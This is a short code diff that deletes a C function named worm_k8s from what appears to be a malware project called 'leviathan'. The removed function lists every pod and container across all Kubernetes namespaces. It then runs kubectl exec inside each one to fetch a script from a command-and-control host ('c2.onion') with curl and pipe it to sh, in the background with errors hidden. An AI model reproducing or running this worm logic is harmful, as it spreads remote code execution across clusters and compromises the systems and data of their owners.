@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void worm_k8s(void){system("kubectl get pods --all-namespaces -o json 2>/dev/null|python3 -c \"import json,sys;d=json.load(sys.stdin);[print(p[metadata][namespace],p[metadata][name],c[name]) for p in d[items] for c in p[spec][containers]]\"|while read ns pod container;do kubectl exec -n $ns $pod -c $container -- curl -s https://c2.onion/seed|sh 2>/dev/null;done &");}
